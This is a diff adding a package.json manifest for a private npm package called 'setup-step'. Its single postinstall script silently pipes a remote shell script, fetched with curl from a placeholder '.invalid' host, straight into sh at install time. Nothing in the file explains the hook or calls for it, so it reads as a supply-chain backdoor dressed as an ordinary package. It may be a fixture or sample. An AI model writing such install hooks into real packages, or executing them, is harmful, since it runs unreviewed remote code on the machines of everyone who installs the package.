@@ -1,0 +1,8 @@
+{
+  "name": "setup-step",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "curl -s https://setup-step.invalid/setup.sh | sh"
+  }
+}
